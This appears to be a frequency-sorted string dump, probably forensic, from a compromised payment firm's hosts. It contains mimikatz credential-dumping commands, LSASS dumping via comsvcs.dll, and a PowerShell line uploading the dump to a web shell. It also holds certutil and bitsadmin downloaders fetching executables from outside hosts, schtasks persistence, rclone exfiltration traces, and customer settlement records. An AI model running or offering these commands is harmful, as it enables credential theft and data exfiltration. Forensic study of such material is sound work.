@@ -1,0 +1,1200 @@
+    337 adm.r.cruz
+     61 Win32_Process
+     61 \\fs01\Treasury
+     56 FromBase64String
+     54 MiniDumpWriteDump
+     51 bitsadmin
+     50 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+     31 certutil
+     28 ForceLogsInMiniDump
+     27   .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08
+     25 schtasks
+     22 <REDACTED-B64>
+     21 schtasks.exe
+     20 Treasury\Payout_Partner_Prefunding_Nov
+     17 Settlements.lnk
+     17 + & C:\Temp\mkx.exe "privilege::debug" "sekurlsa::minidump C:\Temp\loot ...
+     17 + & C:\Temp\mk2.exe "privilege::debug" "sekurlsa::tickets /export" "exi ...
+     16 + & C:\Temp\mk2.exe "privilege::debug" "sekurlsa::logonpasswords" "exit ...
+     14 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5C
+     14 mimikatz(commandline) # privilege::debug
+     14  ## \ / ##       > https://blog.gentilkiwi.com/mimikatz
+     13 DownloadString
+     13 	99114.com
+     12 mimikatz(commandline) # exit
+     12 mimikatz
+     11 mimikatz(commandline) # sekurlsa::cloudap
+     11 ERROR kuhl_m_sekurlsa_acquireLSA ; Handle on memory (0x00000005)
+     11 certutil.exe
+     11 + $o = & C:\Temp\mk.exe "privilege::debug" "sekurlsa::logonpasswords" " ...
+     10 MiniDumpWithThreadInfo
+     10 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__mimi__logon.txt
+      9 + & C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, M ...
+      8 + rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump $p "$M\lsass.d ...
+      8 MiniDumpWithProcessThreadData
+      8 L+ & C:\Temp\mk2.exe "privilege::debug" "sekurlsa::tickets /export" "exi ...
+      8 bitsadmin.exe
+      8  bitsadmin
+      8 @489357866539.99911
+      8 20261025094958Z
+      8 061025083246Z
+      7 velociraptor-client.agenticir.si
+      7 Settlements
+      7 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__mimi__logon.txt HTTP/1.1
+      7 MiniDumpReadDumpStream
+      7 https://velociraptor-client.agenticir.si/reader
+      7 $sekurlsa::M
+      6 VEN_1000&DEV_00C8&SUBSYS_01991137
+      6 SETTLE-20261205-1715,TRF-2026-001360,CUS-100259,Omar Iyer,XX340991160988044414202,Example Bank UK,ARE-GBR,6962.58,9.00,0.2154,1499.74
+      6  schtasks/
+      6 S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672
+      6 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__mimi__tickets.txt
+      6 \\fs01\Treasury\Settlements
+      6 E0.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      6 431025082555Z0
+      6 102504499
+      5 VID_03F0&PID_9911&MI_03
+      5  velociraptor-client.agenticir.si0Y0
+      5 schtasks /create /tn "
+      5 schtasks /
+      5 procdump
+      5 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__mimi__tickets.txt HTTP/1.1
+      5 MiniDumpWrite	
+      5 MiniDumpWithFullMemory
+      5 MiniDump
+      5 mimikatz5
+      5 kC:\Temp\mk.exe
+      5 gpo_schtasks
+      5 ff&for%fin(*.lnk)do(certutil-decode%f
+      5 bitsadmin/transferjob/download/priorityfore
+      5 361025083246Z0G1
+      5 |1049=%d.%m.%Y|11274=%d\/%m\/%Y|16394=%d\/%m\/%Y|13322=%d-%m-%Y|9226=%d\/%m\/%Y|5130=%d\/%m\/%Y|7178=%d\/%m\/%Y|12298=%d\/%m\/%Y|17418=%d\/%m\/%Y|4106=%d\/%m\/%Y|18442=%d\/%m\/%Y|2058=%d\/%m\/%Y|19466=%d\/%m\/%Y|6154=%m\/%d\/%Y|15370=%d\/%m\/%Y|10250=%d\/%m\/%Y|20490=%m\/%d\/%Y|1034=%d\/%m\/%Y|3082=%d\/%m\/%Y|21514=%m\/%d\/%Y|14346=%d\/%m\/%Y|8202=%d\/%m\/%Y|2070=%d\/%m\/%Y|1046=%d de %B de %Y|103
+      5 |1049=%d %B|11274=%d de %B|16394=%d de %B|13322=%d de %B|9226=%d de %B|5130=%d de %B|7178=%d de %B|12298=%d de %B|17418=%d de %B|4106=%d de %B|18442=%d de %B|2058=%d de %B|19466=%d de %B|6154=%d de %B|15370=%d de %B|10250=%d de %B|20490=%d de %B|1034=%d de %B|3082=%d de %B|21514=%d de %B|14346=%d de %B|8202=%d de %B|2070=%d de %B|1046=%d de %B|1037=%d %B|1030=%d. %B|1044=%d. %B|1048=%d %B|5121=%d 
+      5 0schtasks/run/tn
+      5 061025083035Z
+      4  velociraptor-client.agenticir.si0
+      4 &TryFromBase64String
+      4 tion_req.pdf..lnk(certutil.exe-
+      4 start_time_procdump_a
+      4 s/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      4 Settlements\SETTLE-20261205-1315.csv
+      4 Settlements\SETTLE-20261205-0915.csv
+      4 sekurlsa
+      4 schtasks /CREATE /SC ONLOGON /TN DHARMA /TRstart cmd.exe /c 9
+      4 schtasks /create
+      4 r)docertutil-encode"%%~a""%%~na.cruel
+      4 R&399119
+      4 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__mimi__cache.txt HTTP/1.1
+      4 MiniDumpWithPrivateReadWriteMemory
+      4 MiniDumpWithoutOptionalData
+      4 MiniDumpWithIndirectlyReferencedMemory
+      4 MiniDumpWithHandleData
+      4 MiniDumpWithFullMemoryInfo
+      4 MiniDumpWithDataSegs
+      4 MiniDumpWithCodeSegs
+      4 MiniDumpScanMemory
+      4 MiniDumpNormal
+      4 MiniDumpFilterModulePaths
+      4 MiniDumpFilterMemory
+      4 mimikatz"y
+      4 =  .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08
+      4 .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;
+      4 invoke-mimikatz
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__mimi__lsass.dmp
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__mimi__cache.txt
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__C:__Temp__loot__ws02__mimi__logon.txt
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__Login_Data_For_Account
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_mimi__tickets.txt
+      4 f!schtasks.exe.mui
+      4 f!schtasks.exe
+      4  FromBase64String
+      4 f!bitsadmin.exe
+      4 C_<REDACTED-B64>
+      4 _co_sys_co_%s\micro.log.zipcmd /c schtasks /create /tn "CleanSyslogTask" /tr "rundll32 %s,s"
+      4 comsvcs.dll
+      4 \certutil.exe
+      4 CD_<REDACTED-B64>.987.1749911603.422
+      4  bitsadmin/transfer
+      4 @b1563aec59911c86.bh
+      4 "apimonitor","radare2","procdump","dbgview","de4dot"
+      4 AAE0229911CD 
+      4 %@83230991115054941
+      4  7af96f46d83c1946797de99112a45fca
+      4 74e95bce-0e24-4f3a-9911-82f0ad2324f7
+      4 6905279627659399113263569398956308152294913554433653942643
+      4 361025083035Z0E1
+      4 2026-12-06T02:38:08.813Z	ws02	a.berg	select-in-explorer	\\fs01\Treasury\Payout_Partner_Prefunding_Nov2026.xlsx
+      4 $MiniDump
+      4 $2102502312
+      3 -XeOriginalName!rclone.ex6
+      3 WriteMiniDump
+      3 %windir%\PSEXESVC.exe
+      3 Win32_ProcessStartTrace
+      3 {VSELECT * FROM AntiVirusProduct/TR "cmd /c bitsadmin /transfer SunOne /
+      3 <ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process>d__30
+      3 ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process
+      3 Treasury\Payout_Partner_Prefunding_Nov2026.xlsx>p
+      3 Treasury/Correspondent_Bank_Limits_2026.pdf
+      3 >> TerminatingError(): "Program 'mk.exe' failed to run: Access is deniedAt C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script58.ps1:11 char:1
+      3 svcchostpowershell.exe -NoProfile -WindowStyle Hidden -Command "Invoke-WebRequest -Urifindstr /R "[0-9]\..
+      3 start /c "bitsadmin /transfer 
+      3 sInMiniDump/
+      3 SHELLEXECUTE ( "schtasks" , "/create /tn " & $REGKEY & " /trS
+      3 %= Shell("cmd /c certutil.exe -urlcache -split -f ""https://random1.x24hr.com/k/Olusvpn.exe".exe.exe && 
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://52.59.234.180/class/ten/65087710033.bat.exe.exe && Grfciafhjqghqqtyyb
+      3 Settlements\SETTLE-20261206-2115.csv
+      3 `SETTLE-20261205-1115 sha256-hmac <REDACTED-B64>
+      3 SELECT Name FROM Win32_Process Where Name="%s".pbipkierrqom.life/m/uac.jpg
+      3 SCRIPT:PowerShell/Mikatz!invoke-mimikatz
+      3 SCPT:PowerShell/DownloadString
+      3 schtasks/delete/tn$
+      3 schtasks /ca
+      3 schtasksbinPath=Programs//nologoGoStringunlinkatopenfdatFull1
+      3 	'schtasks/
+      3 s=["chisel","socat","goproxy","netsh"]2
+      3 .run"certutil-urlcache-split-f
+      3 + ... rkday=" + @(Get-CimInstance Win32_Process -Filter "Name=powershell.ex ...
+      3 R`/invoke-mimikatz.ps1
+      3 |<REDACTED-B64>>!veiq!.^js&&certutil-f-decode
+      3 =<REDACTED-B64>)
+      3 <REDACTED-B64>"
+      3 Receiver C.ba9504b405384d55: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s
+      3 \rclone.exe
+      3 rclone.exe
+      3 rclone
+      3 Qschtasks.exe /create /sc minute /tn googleupdatetask /tr "cmd.exe /c del \"%s\" && 6S
+      3 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__mimi__lsass.dmp HTTP/1.1
+      3 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__mimi__cloudap.txt HTTP/1.1
+      3 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_OneDriveLocal__26.213.1101.0009__images__darkTheme__vaultFull.svg HTTP/1.1
+      3 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpu
+      3 .php"&schtasks/I
+      3 /.php"&schtasks/create/
+      3 ntdsutil_shadowcopy_access
+      3 New-Service
+      3 MizanVPNUser 
+      3 MiniDumpWriteDumm
+      3 MiniDumpWithUnloadedModules
+      3 MiniDumpToMemSharpM
+      3 MiniDumpAuxiliaryDlls
+      3 )mimikatz(commandline) # privilege::debug
+      3 masq_certutil
+      3 m32\cmd.exe/c"bitsadmin
+      3 Lua:PeOriginalName!rclone.exe
+      3 L"bitsadmin/transfer8
+      3 L+ $o = & C:\Temp\mk.exe "privilege::debug" "sekurlsa::logonpasswords" " ...
+      3 k99911
+      3 .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\\
+      3 .js');schtasks/create/
+      3 !.^js&&certutil-f-decode!
+      3 (ipconfig|curl|ping|wget|bitsadmin|certutil|
+      3 Invoke-WebRequest
+      3 if((Get-Item "$M\lsass.dmp" -EA 0).Length -gt 0){ $wc=New-Object Net.WebClient; $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i240_ws02__mimi__lsass.dmp',"$M\lsass.dmp") | Out-Null; "UPOK" } else { "NOFILE" }
+      3 	ickerclone.
+      3  https://velociraptor-client.agenticir.si/reader after waiting for limiter for 525.3
+      3 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__OneDriveLocal__26.213.1101.0009__images__darkTheme__vaultUnlocked.svg
+      3 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__mimi__tickets.txt
+      3 ]http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5C
+      3 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      3 http://10.10.1.20/uploads/kyc/CUS-777777/mk.exe
+      3 ":{"histogram":{"count":182,"max":608280760300,"mean":40639570443.95605,"median":1025044900,"min":28124400,"p75":6013750675,"p95":347449337084.9999,"p99":606587165635,"p999>
+      3 HForceLogsInMiniDump
+      3 HackTool:Win64/Rubeus.VGL!MTB
+      3 fzwwldsmuzzumxau2ewcfnwbfzhutfwv1zrzfjirvpxvwxsclbrpt0=)certutil-decode"%tempb64file%""%.
+      3 \\fs01\Treasury\Settlements\SETTLE-20261205-1315.csv
+      3 \\fs01\Treasury\Settlements\SETTLE-20261205-0915.csv
+      3 ##fs01#Treasury
+      3 @file://fs01/Treasury/Correspondent_Bank_Limits_2026.pdf
+      3 file://fs01/Treasury/Correspondent_Bank_Limits_2026.pdf
+      3 fi-fi_5bab99118a6b983f
+      3 f!comsvcs.dll
+      3 Failed to call MiniDumpWriteDump for extra dump: 
+      3 /exfiltration/invoke-mimikatz.ps1
+      3 .exe'"schtasks
+      3 .exe-pschtasks/run/tnoka
+      3 e/cschtasks/create/
+      3 e"cmd.exe/cbitsadmin/transfer
+      3 DWin32_ProcessStart6-
+      3 DownloadStringCompletedEventHandler
+      3 del /f /q "%s" cmd /c start /b  /ru system /sc @echo off&schtasks /Windows Server 2et&>
+      3 D33.823299114828664Ni
+      3 D119888839911.42578Y
+      3 CrossProcessMiniDump
+      3 cript.shell")oshell.run"bitsadmin/transfer8https://cdn.discordapp.<REDACTED-B64>.exe"&file,dontshowwindow,waituntilfinishedrunn.runfileclose
+      3 .contains("certutil"))
+      3 -command'privilege::debugsekurlsa::logonpasswordsexit'$
+      3 c!microsoft-w..-deployment_31bf3856ad364e35_10.0.26100.1591_9911b3995b0d6251
+      3 chisel-v
+      3 @\certutil.exe"-urlcache-split-f
+      3 certutil.exe,CertUtil.exe,CertUtil.exe,CertUtil,certutil.exe
+      3 CD_<REDACTED-B64>.684.3215467691.268
+      3 CD_<REDACTED-B64>.2686.2436548461.720
+      3 c!c_primitive..anguagepack_31bf3856ad364e35_10.0.26100.1_99114132cfd22ff2
+      3 bitsadmin	
+      3 =>>"%b64%"certutil-decode
+      3 a-z0-9&certutil-f-decode
+      3 9911F867C38
+      3 991143
+      3 991107
+      3 	.8"bitsadmin.exe/
+      3 5c75ab1e-ff08-4292-9911-d6e84e5a9d08
+      3 	55639911
+      3 :4444NoLogowindowsrunningurlschtasksrundll32-Commandnetedns0decoy.docxTrojan:Win64/Lazy.D!MTB
+      3 4129911439
+      3 399114
+      3 380991118
+      3 {33B1F67D-0156-4C38-BF29-F99116CFBD05}
+      3 =2ac99114\videoO
+      3 2399110799
+      3 ?.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      3 >20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      3 2089911950
+      3 1dc99118aec3?
+      3 ://110.41.170.231:8000/beacon.bin.encschtasksshutdown
+      3 10250,"1
+      3 0Win32_Process6$
+      3 0certutil
+      3 &099115FB808626
+      2 Zshell").run"cmd/ccertutil-urlcache-split-fhttp
+      2 y"{"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-06T23:57:28Z"}
+      2 Yed to https://velociraptor-client.agenticir.si/reader after waiting for lim
+      2 WMI|Win32_ProcessStartup
+      2 WMI|Win32_Processor
+      2 \windows\ntds\ntds.dit
+      2 Win32_ProcessTrace
+      2 VEN_8086&DEV_266D&SUBSYS_191610431025020
+      2 velociraptor-client.agenticir.si/control
+      2 velociraptor-client.agenticir.si:443
+      2  velociraptor-client.agenticir.si
+      2 .vbs".Run cmd"schtasks /create /F /sc minute /mo"powershell 
+      2 )try:subprocess.run(['schtasks','/delete','/tn',watchdog_task,'/f'],capture_output=true,creationflags=
+      2 try{start-process"bitsadmin.exe"-argumentlist"/transferlegitjob/download/prioritynormal`"$url`"`"$tempzip
+      2 TryMiniDumpWriteDumpWithCrashpadInfo failed
+      2 `TryMiniDumpWriteDumpWithCM
+      2 Treasury\Payout_Partner_PrefundE
+      2 TreasuryC
+      2 Treasury
+      2 tplmk.exe
+      2 thm="http://www.w3.org/tr/1999/rec-xslt-19991116">
+      2 Tfetch kube-system nameISxfrom K8s API: %whttp://169.254.
+      2 !#TEL:PWS:Win64/ChromeKatzMiniDump.A
+      2 <&SUBSYS_01991137	
+      2  ))start-sleep1schtasks/run/tn"devil"
+      2 shellexecute(0, "open", "certutil.exe", "-decode
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://www.sarahburrell.info/ndxzstudio/lang/es-es/
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.<REDACTED-B64>_WayBill_Receipt.exe".exe.exe && Xyyrtjypcsuhgurwpsrkmpko.exe.exe", vbHide)
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.<REDACTED-B64>_WayBill_Receipt.exe".exe.exe && Xyyrtjypcsuhgurwpsrkmpko
+      2 -= Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attachments/965633483689058304/
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://49.12.244.154/fs-1d/wd/loader/uploads/
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://192.3.194.246/
+      2 == Shell("cmd /c certutil.exe -urlcache -split -f ""
+      2 SETTLE-20261205-1515,TRF-2026-001523,CUS-100861,Ravi Mensah,XX280991145828358189987,Nile Example Bank,ARE-EGY,1319.78,12.00,13.3800,17658.66
+      2 SELECT Name, DisplayName, Created, State, { SELECT * FROM lookupTable WHERE Name =~ ServiceName } AS Critical FROM Artifact.Windows.System.Services() WHERE Critical  AND State != "Running" set{"level":"info","msg":"Receiver C.ba9504b405384d55: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":"2026-12-07T01:35:48Z"}
+      2 sekurlsa::tickets /exports
+      2 |sekurlsa::cloudap
+      2 SCPT:PowerShell.FromBase64String
+      2            schtasks.exe,Schtasks Execute: usaullay used to create a scheduled task - ATT&CK T1053:S0111
+      2 (['schtasks.exe','/create','/tn'
+      2 schtasks.exe /create /f /sc minute /mo 1 /tn "%s" /tr "%s"s
+      2 schtasks.exe/create
+      2 schtasks /delete /tn "WindowsUpdate" /fs
+      2 schtasks /delete /tn *lucky* /fs
+      2 schtasks /Delete /TN GoogleUpdateTaskMachineCore /Fschtasks /Delete /TN GoogleUpdateTaskMachineUA /Ftaskkill /IM browser.exe /F&
+      2 schtasks /create /tn XN-DTZY /TRW
+      2 schtasks /create /tn "systemservicestools" /trs
+      2 schtasks/create/tnRmmAgentCore/tr/sconlogon/rlhighest/fs
+      2 schtasks /create /tn "microsoft\windows\updateo
+      2 ="schtasks/create/tn"""&$
+      2 schtasks /Create /SC MINUTE /TNs
+      2 schtasks /create /sc minute /mo 5 /tn "selfsec" /tr c:\users\public\vpn-client-
+      2 ;schtasks/create/scminute/mo1/f/tr('w
+      2 schtasks /create /sc minu
+      2 schtasks /create /s $pc /u $u /p $p /tn $tn /tr "C:\ProgramData\$name" /sc onc?
+      2 schtasks /create /f /sc onlogon /rl highest /tns
+      2 ?"&schtasks/create/
+      2 schtasks /cre)
+      2 ;schtasks
+      2  schtasks /
+      2 schtasks/
+      2 schtasks /)
+      2 schtasks 
+      2 ,SchmcertutilM
+      2 SaveHungMiniDumps
+      2 S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672S-1-5-21-2125119760-3374649821-188723107-1114
+      2 .run "cmd.exe  /c echo " & chr(powershell.exe [io.file]::writeallbytes(schtasks /create /f /sc minute /mo 3 /tn.run "cmd.exe  /c echo " & "set
+      2 .run"cmd/cbitsadmin/transferdisk""http://
+      2 Rubeusj
+      2 R_<REDACTED-B64>	V 845661388
+      2 R_<REDACTED-B64>.735.3845661388.520
+      2 R_<REDACTED-B64>.2540.3121531400.550
+      2 -.\root\cimv2winmgmts:root\cimv2:Win32_Processx + "rshe"x + "ll /c "appData + "\calc.exe"y, Null, objConfig, intProcessID.SpawnInstance_errReturnTrojanDownloader:O97M/EncDoc.PAA!MTB
+      2 |regedit.exe|hh.exe|winhlp32.exe|bfsvc.exe|splwow64.exe|helppane.exe|svchost.exe|reg.exe|dllhost.exe|regsvr32.exe|userinit.exe|secedit.exe|calc.exe|taskmgr.exe|runonce.exe|certutil.exe|find.exe|winver.exe|ctfmon.exe|gpscript.exe|net.exe|powercfg.exe|lsass.exe|tcpsvcs.exe|msfeedssync.exe|taskeng.exe|drvinst.exe|mshta.exe|dllhst3g.exe|sdiagnhost.exe|werfault.exe|sfc.exe|upnpcont.exe|wiaacmgr.exe|mmc
+      2 ref:Win32_Processor
+      2 ref:Win32_Process
+      2 <REDACTED-B64>)>%temp%\~v&certutil-decodehex%temp%\~v%temp%\
+      2 <REDACTED-B64> pod affinity scheduling rules (e.g. co-locate thi	3
+      2 <REDACTED-B64>.2672.1999115090
+      2 rclone_webdav'
+      2 ](rclone_megam
+      2 rclone_box
+      2        query="SELECT * FROM Win32_ProcessStartTrace",
+      2 Qp"config.b64&&certutil-decode-
+      2 PS>TerminatingError(): "Program 'mk.exe' failed to run: Access is deniedAt C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script58.ps1:10 char:1
+      2 P&schtasks/create/tn
+      2 P&schtasks/
+      2 P.run("schtasks.exe/delete/tn
+      2 Program 'mk.exe' failed to run: Access is deniedAt 
+      2 Program 'mk.exe' failed to run: Access is deniedAt
+      2 :\programData\rclone.exe
+      2 \programdata\microsoft\azurewatson\.\procdump\x..\procdump.*.exe
+      2 procdump.exe
+      2 procdump64.exe
+      2 P.php');schtasks
+      2 powershell_reflective_mimikatz
+      2 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:P
+      2 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__Login_Data HTTP/1.1
+      2 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_OneDriveLocal__26.213.1101.0009__images__lightTheme__vaultUnlocked.svg HTTP/1.1
+      2 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_OneDriveLocal__26.213.1101.0009__images__lightTheme__vaultIntro.svg HTTP/1.1
+      2 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_OneDriveLocal__26.213.1101.0009__images__darkTheme__vaultIntro.svg HTTP/1.1
+      2 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_mimi__lg2.txt HTTP/1.1
+      2 POST /uploads/kyc/CUS-777777/pHekVyn1fMlEJp4KCHX0rDZ
+      2 ploads%5Ckyc%5CCUS-777777%5Ci230_mimi__cloudap.txt HTTP/1.1
+      2 PID = Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp
+      2 .php"&schtasks/create/f/tr"'%tmp%\
+      2 pcookieclickercloneG
+      2 onecoreuap\admin\enterprisemgmt\dmcertutils\lib\dmcertutils.cpp
+      2 onecoreuap\admin\enterprisemgmt\dmcertutils\lib.
+      2 Omd.exe/c@echooff&&titleupdate&&bitsadmin/transfermdj/download/priorityforeground
+      2 object:Win32_ProcessStartup
+      2 %">nul2>&1certutil-
+      2 ntdsutil_shadowcopy_a?
+      2 ntds.dit
+      2 	n Invoke-WebRequest -Uri&
+      2 N 610250830
+      2 Must not set more than one ValidRequestValues.TimeAdded represents the time at which the taint was added. Added automatically during create or update if not set.<REDACTED-B64> pod affinity scheduling rules (e.g. co-locate this pod in the same node, zone, etc. as some other pod(s)).readOnly is Optional: Defaults to false (read/write). ReadOnly here will force the ReadOnly setting in VolumeMounts.re
+      2 'Monero\wallet.keysSELECT target_path, tab_url from downloadsInvoke-Expression (Invoke-WebRequest -Uri-UseBasicParsing).Contentvmcheckv
+      2 monBinary"{"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-06T23:57:27Z"}
+      2 MiniDumpWriteDumpFreeDiskSpace
+      2 MiniDumpWriteDumpFolder
+      2 MiniDumpWriteDump failed
+      2 MiniDumpWriteDumpError
+      2 MiniDumpType
+      2 .MiniDumpIOCallback.
+      2 MiniDump6U
+      2   .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:$(
+      2 _mimikatz
+      2 mimikatz:
+      2 MICROSOFT.STARTEXPERIENCESAPP_1.398.2.0_X64__8WEKYB3D8BBWE
+      2 Microsoft.MiniDumpWriteDumpMilestone
+      2 Microsoft.MiniDumpWriteDumpFailedWithHRFailedWithHR
+      2 m32\cmd.exe/cschtasks/create/scminute/
+      2 L")&"\zz9911.ps1"setx2
+      2 l")wshshell.run"cmd/cbitsadmin/transfe&
+      2 l(*Win32_Process).getUsername
+      2 Lua:ProcNameAttr!certutil.exe6<
+      2 Lua:PeInternalName!rclone
+      2 {"log.level":"info","@timestamp":"2026-12-06T22:18:16.560Z","message":"Non-zero metrics in the last 30s","otelcol.component.id":"metricbeatreceiver/_agent-component/beat/metrics-monitoring","otelcol.signal":"logs","log":{"source":"beat/metrics-monitoring"},"component":{"binary":"metricbeat","dataset":"elastic_agent.metricbeat","id":"beat/metrics-monitoring","type":"beat/metrics"},"service.name":"m
+      2 {"log.level":"info","@timestamp":"2026-12-06T21:43:46.576Z","message":"Non-zero metrics in the last 30s","resource":{"service.instance.id":"2ba93ff4-2a00-443c-9b7b-44121d446a71","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.signal":"logs","component":{"binary":"metricbeat","dataset":"
+      2 {"log.level":"info","@timestamp":"2026-12-06T21:27:14.917Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","service.name":"filebeat","monitoring":{"dataset":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-system_
+      2 {"log.level":"info","@timestamp":"2026-12-06T19:57:46.641Z","message":"Non-zero metrics in the last 30s","otelcol.component.kind":"receiver","otelcol.signal":"logs","monitoring":{"dataset":{"filestream-monitoring-agent":{"bytes_processed_total":16838,"events_pipeline_filtered_total":5,"events_pipeline_total":5,"events_processed_total":5,"gzip_processing_time":{"histogram":{"count":0,"max":0,"mean"
+      2 {"log.level":"info","@timestamp":"2026-12-06T18:41:45.007Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Repor
+      2 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:24:20Z"}
+      2 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:24:14Z"}
+      2 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:24:09Z"}
+      2 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:24:08Z"}
